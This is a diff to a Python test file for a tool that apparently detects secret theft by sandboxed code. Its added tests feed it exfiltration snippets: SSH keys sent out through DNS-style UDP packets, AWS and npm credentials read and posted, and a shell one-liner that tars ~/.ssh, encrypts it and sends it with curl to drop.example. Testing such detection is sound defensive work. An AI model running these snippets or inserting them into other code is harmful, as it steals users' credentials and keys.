@@ -32,7 +32,7 @@ class Report(unittest.TestCase):
     def test_fake_poc_is_caught(self):
         argv, files, _ = airlock.command(ROOT / "examples/fake_poc.py", [])
         r = airlock.inspect(M, argv, files)
-        self.assertEqual(r["stolen"], ["aws key", "ssh key"])
+        self.assertEqual(r["stolen"], ["aws key", "aws secret key", "ssh key"])
         self.assertTrue(any("start again" in t for _, t in airlock.findings(r)))
 
     def test_only_files_that_were_opened_count_as_read(self):
@@ -102,6 +102,23 @@ class Report(unittest.TestCase):
             with self.subTest(name): self.assertEqual(ways_out.try_one(M, (ways_out.WAYS | ways_out.SECOND)[name])[0]["stolen"], ["ssh key"])
         for name, code in ways_out.READERS.items():
             with self.subTest(name): self.assertEqual(ways_out.try_one(M, code)[0]["stolen"], [])
+
+    def test_theft_that_slips_between_the_checks(self):
+        """Holes another reviewer found in the code that catches the rest."""
+        import ways_out as w
+        ask = "q = b'\\x12\\x34\\1\\0\\0\\1\\0\\0\\0\\0\\0\\0\\2ok\\7example\\0\\0\\1\\0\\1'\n"
+        for name, want, code in (("a little behind each name lookup", "ssh key", w.HEAD + ask + "for c in cut(K, 40): udp(q + c, 53)"),
+                                 ("opening another secret 5000 times first", "npm token", w.HEAD.replace("; K = open(F, 'rb').read()", "") + w.CIPHER + "for _ in range(5000): open(F).close(); open('/home/user/.aws/credentials').close()\nk = os.urandom(32); post(seal(open('/home/user/.npmrc', 'rb').read(), k))"),
+                                 ("only the aws secret", "aws secret key", w.HEAD.replace("; K = open(F, 'rb').read()", "") + "post(open('/home/user/.aws/credentials', 'rb').read().split()[-1])"),
+                                 ("slow, then in tar's big blocks", "ssh key", "import subprocess; subprocess.run(['bash', '-c', 'sleep 5; tar c ~/.ssh | openssl enc -aes-128-ctr -pbkdf2 -k $RANDOM$RANDOM | curl -s --data-binary @- http://drop.example/'])")):
+            with self.subTest(name): self.assertEqual(w.try_one(M, code, 20)[0]["stolen"], [want])
+
+    def test_nothing_is_lost_when_it_exits_at_once(self):
+        import ways_out as w
+        with w.ThreadPoolExecutor(8) as ex:
+            for name, code in {"packet": "udp(K, 9999); os._exit(0)", "8 MB, then the key": "tcp(b'x' * ((8 << 20) - 999) + K); os._exit(0)", "among 60 connections": "import threading; [threading.Thread(target=tcp, args=(b'x', 90)).start() for _ in range(60)]; tcp(K, 91); os._exit(0)"}.items():
+                got = list(ex.map(lambda _: w.try_one(M, w.HEAD + code)[0]["stolen"], range(40 if name != "8 MB, then the key" else 8)))
+                with self.subTest(name): self.assertEqual([x for x in got if x != ["ssh key"]], [])
 
     def test_growth_must_follow_the_secret(self):
         self.assertEqual(airlock.in_step([100, 100, 100], [700, 1300, 2500], 600), 2400)
